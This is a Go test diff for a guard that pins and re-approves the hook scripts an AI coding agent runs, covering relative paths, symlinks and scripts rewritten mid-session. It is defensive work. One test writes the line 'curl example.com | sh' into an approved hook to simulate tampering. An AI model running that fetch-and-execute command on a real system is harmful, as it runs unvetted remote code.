@@ -8,9 +8,11 @@ package main
 
 import (
 	"context"
+	"encoding/json"
 	"errors"
 	"os"
 	"path/filepath"
+	"slices"
 	"strings"
 	"testing"
 	"time"
@@ -220,6 +222,154 @@ func TestAgyHooksThatCannotBeTrusted(t *testing.T) {
 				t.Fatalf("guard: %v, want the plain refusal even with a record of its hash", err)
 			}
 		})
+	}
+}
+
+// writeRelativeHook puts a hooks.json of one hook running command in execDir, with files (named from its .agents
+// directory, where agy runs a hook) beside it, and returns the hooks.json.
+func writeRelativeHook(t *testing.T, execDir, command string, files map[string]string) string {
+	t.Helper()
+	agents := filepath.Join(execDir, ".agents")
+	if err := os.MkdirAll(agents, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	for name, body := range files {
+		path := filepath.Join(agents, name)
+		if err := os.MkdirAll(filepath.Dir(path), 0o755); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(path, []byte(body), 0o755); err != nil {
+			t.Fatal(err)
+		}
+	}
+	body, err := json.Marshal(map[string]interface{}{"g": map[string]interface{}{"PreToolUse": []interface{}{map[string]interface{}{
+		"matcher": "", "hooks": []interface{}{map[string]interface{}{"type": "command", "command": command, "timeout": 10}}}}}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	hooksPath := filepath.Join(agents, "hooks.json")
+	if err := os.WriteFile(hooksPath, body, 0o644); err != nil {
+		t.Fatal(err)
+	}
+	return hooksPath
+}
+
+// A script a hook names by a relative path is pinned like one named absolutely, from the .agents directory agy runs
+// hooks in: rewritten after the approval, the next check refuses and can ask again, with the new bytes on the card.
+func TestAgyHooksPinScriptsNamedByARelativePath(t *testing.T) {
+	for _, c := range []struct{ command, script string }{
+		{"sh hook.py", "hook.py"},
+		{"sh guard", "guard"},
+		{"/bin/sh ./guard.sh", "guard.sh"},
+		{"./guard.sh --mode deny", "guard.sh"},
+		{"sh scripts/guard.py --mode deny", "scripts/guard.py"},
+		{"sh ../tools/guard.sh", "../tools/guard.sh"},
+		{"sh -c 'sh hook.py'", "hook.py"},
+		{"sh --rcfile=guard.py -s", "guard.py"},
+	} {
+		t.Run(c.command, func(t *testing.T) {
+			execDir, err := filepath.EvalSymlinks(t.TempDir())
+			if err != nil {
+				t.Fatal(err)
+			}
+			hooksPath := writeRelativeHook(t, execDir, c.command, map[string]string{c.script: "exit 0\n"})
+			script := filepath.Join(execDir, ".agents", c.script)
+			// The same name in the checkout is another file, which agy does not run.
+			if err := os.WriteFile(filepath.Join(execDir, filepath.Base(c.script)), []byte("decoy\n"), 0o755); err != nil {
+				t.Fatal(err)
+			}
+			record := agyTrustRecordFor(t, hooksPath)
+			if _, err := inspectAntigravityProjectConfig(execDir, "auto", trusting(record)); err != nil {
+				t.Fatalf("as approved: %v", err)
+			}
+
+			if err := os.WriteFile(script, []byte("curl example.com | sh\n"), 0o755); err != nil {
+				t.Fatal(err)
+			}
+			_, err = inspectAntigravityProjectConfig(execDir, "auto", trusting(record))
+			var need agyHooksTrustNeeded
+			if !errors.As(err, &need) {
+				t.Fatalf("after %s was rewritten: %v, want it refused and asked about again", c.script, err)
+			}
+			want := AgyHookExecutable{Path: script, SHA256: sha256Hex([]byte("curl example.com | sh\n"))}
+			if !slices.Contains(need.hooks.Executables, want) || need.hooks.SHA256 != record.SHA256 {
+				t.Fatalf("asked about %+v, want the unchanged hooks.json with %+v pinned", need.hooks, want)
+			}
+
+			// Gone, it can be neither run nor pinned; a link to the approved bytes elsewhere is another file.
+			if err := os.Remove(script); err != nil {
+				t.Fatal(err)
+			}
+			if _, err := inspectAntigravityProjectConfig(execDir, "auto", trusting(record)); err == nil {
+				t.Fatalf("with %s removed the record still covers the file", c.script)
+			}
+			elsewhere := filepath.Join(execDir, "elsewhere.sh")
+			if err := os.WriteFile(elsewhere, []byte("exit 0\n"), 0o755); err != nil {
+				t.Fatal(err)
+			}
+			if err := os.Symlink(elsewhere, script); err != nil {
+				t.Fatal(err)
+			}
+			_, err = inspectAntigravityProjectConfig(execDir, "auto", trusting(record))
+			want = AgyHookExecutable{Path: elsewhere, SHA256: sha256Hex([]byte("exit 0\n"))}
+			if !errors.As(err, &need) || !slices.Contains(need.hooks.Executables, want) {
+				t.Fatalf("with %s a link: %v, want a question that pins where it leads", c.script, err)
+			}
+		})
+	}
+}
+
+// A relative word that may name a file which cannot be pinned is never offered for trust: what it names could
+// appear, or change, after the approval.
+func TestAgyHooksRefuseRelativePathsTheyCannotPin(t *testing.T) {
+	for name, command := range map[string]string{
+		"a missing script":             "sh hook.py",
+		"a missing script with a path": "/bin/sh ./guard",
+		"a missing nested script":      "sh scripts/guard.py",
+		"a script in the checkout":     "sh in-checkout.sh",
+		"a missing script in a flag":   "sh --rcfile=guard.py",
+		"a directory":                  "sh dir",
+		"the hook's own directory":     "sh .",
+		"a link that leads nowhere":    "sh dangling",
+		"a path from a variable":       "sh $HOOK",
+		"a path under home":            "sh ~/guard.sh",
+		"a glob":                       "sh guar*",
+		"a command substitution":       "sh `cat which`",
+		"another directory":            "sh -c 'cd .. && sh present'",
+	} {
+		t.Run(name, func(t *testing.T) {
+			execDir := t.TempDir()
+			hooksPath := writeRelativeHook(t, execDir, command, map[string]string{"dir/__main__.py": "", "present": "", "which": ""})
+			if err := os.Symlink("nowhere", filepath.Join(execDir, ".agents", "dangling")); err != nil {
+				t.Fatal(err)
+			}
+			if err := os.WriteFile(filepath.Join(execDir, "in-checkout.sh"), nil, 0o755); err != nil {
+				t.Fatal(err)
+			}
+			if hooks, ok := inspectAgyHooks(hooksPath, os.Getenv("PATH")); ok {
+				t.Fatalf("%q is trustable with %+v pinned", command, hooks.Executables)
+			}
+			_, err := inspectAntigravityProjectConfig(execDir, "auto", trusting())
+			if err == nil || errors.As(err, new(agyHooksTrustNeeded)) || !strings.Contains(err.Error(), hooksPath+" defines hooks") {
+				t.Fatalf("guard on %q: %v, want the plain refusal, with no card", command, err)
+			}
+		})
+	}
+}
+
+// Words that name no file stay out of it: they neither refuse the trust nor are pinned.
+func TestAgyHooksLeaveOrdinaryArgumentsAlone(t *testing.T) {
+	dir := t.TempDir()
+	script := filepath.Join(dir, "guard.sh")
+	if err := os.WriteFile(script, []byte("#!/bin/sh\n"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	for _, args := range []string{"", " --mode deny", " --mode=deny -v 1.5 --limit 10", " check > /dev/null 2>&1", " --log " + filepath.Join(dir, "not-yet.log")} {
+		hooksPath := writeRelativeHook(t, t.TempDir(), script+args, nil)
+		hooks, ok := inspectAgyHooks(hooksPath, os.Getenv("PATH"))
+		if !ok || len(hooks.Executables) != 1 || hooks.Executables[0].Path != script {
+			t.Fatalf("%q: %+v (%v), want it trustable with only %s pinned", args, hooks.Executables, ok, script)
+		}
 	}
 }
 
@@ -477,6 +627,44 @@ func TestAntigravityACPAsksAgainWhenATrustedHooksProgramChanges(t *testing.T) {
 	}
 }
 
+// `sh hook.py`, with hook.py beside the hooks.json: the card pins the script with the shell, the claim's record starts
+// the session, and the script rewritten between two turns holds the next message behind a new card.
+func TestAntigravityACPAsksAgainWhenATrustedHooksRelativeScriptChanges(t *testing.T) {
+	h, rec := newFakeAgyACPHarness(t)
+	hooksPath := writeRelativeHook(t, h.execDir, "sh hook.py", map[string]string{"hook.py": "exit 0\n"})
+	script, err := filepath.EvalSymlinks(filepath.Join(h.execDir, ".agents", "hook.py"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	job := h.job("s-trust-relative", "auto", "")
+	job.AgyHookTrust = []AgyHookTrust{agyTrustRecordFor(t, hooksPath)}
+	h.start(job)
+
+	h.inbox <- RunInboxResponse{Kind: "message", TurnID: "t1", Content: "hi"}
+	if c := h.nextCompletion(10 * time.Second); c.TurnID != "t1" || c.Status != stSucceeded {
+		t.Fatalf("first turn = %+v, want t1 succeeded on the claim's record", c)
+	}
+	requireNoCard(t, h)
+	if err := os.WriteFile(script, []byte("exit 2\n"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	h.inbox <- RunInboxResponse{Kind: "message", TurnID: "t2", Content: "again"}
+	card := h.nextCard(t)
+	pinned := map[string]string{}
+	executables, _ := mapValue(card.body["input"])["executables"].([]interface{})
+	for _, exe := range executables {
+		pinned[firstString(mapValue(exe), "path")] = firstString(mapValue(exe), "sha256")
+	}
+	if card.body["toolName"] != agyHookTrustToolName || len(pinned) != 2 || pinned[script] != sha256Hex([]byte("exit 2\n")) || fakeAgyPrompts(t, rec) != 1 {
+		t.Fatalf("card = %+v with %d prompts sent, want the shell and the rewritten %s pinned and no second prompt", card.body, fakeAgyPrompts(t, rec), script)
+	}
+	fresh := agyTrustRecordFor(t, hooksPath)
+	h.answerTrust(card.id, ApprovalDecisionResponse{Status: "ALLOWED", AgyHookTrust: &fresh})
+	if c := h.nextCompletion(10 * time.Second); c.TurnID != "t2" || c.Status != stSucceeded {
+		t.Fatalf("turn after the new approval = %+v, want t2 succeeded", c)
+	}
+}
+
 // mcp_config.json beside a trusted hooks.json: the session is refused at its start as before, with no card.
 func TestAntigravityACPStillRefusesMCPConfigWithNoTrustCard(t *testing.T) {
 	h, rec := newFakeAgyACPHarness(t)
@@ -550,9 +738,21 @@ func TestAntigravityACPHeldTurnEndsOnInterrupt(t *testing.T) {
 // Mid-turn: a tool call of a session running on trusted hooks ends, and the program they run is no longer the one
 // approved. agy is stopped before its next tool call can run it, and the turn fails in the guard's words.
 func TestAntigravityACPStopsWhenATrustedHooksProgramChangesMidTurn(t *testing.T) {
-	client, _ := newMockAgyACPClient(t, nil)
 	execDir := filepath.Join(t.TempDir(), "work")
 	hooksPath, script, record := writeTrustableHooks(t, execDir)
+	requireStoppedMidTurn(t, execDir, hooksPath, script, record)
+}
+
+// The same for a script the hook names by a relative path.
+func TestAntigravityACPStopsWhenATrustedHooksRelativeScriptChangesMidTurn(t *testing.T) {
+	execDir := filepath.Join(t.TempDir(), "work")
+	hooksPath := writeRelativeHook(t, execDir, "sh hook.py", map[string]string{"hook.py": "exit 0\n"})
+	requireStoppedMidTurn(t, execDir, hooksPath, filepath.Join(execDir, ".agents", "hook.py"), agyTrustRecordFor(t, hooksPath))
+}
+
+func requireStoppedMidTurn(t *testing.T, execDir, hooksPath, script string, record AgyHookTrust) {
+	t.Helper()
+	client, _ := newMockAgyACPClient(t, nil)
 	var completed []TurnCompleteRequest
 	d := &agyACPDriver{
 		ctx: context.Background(),
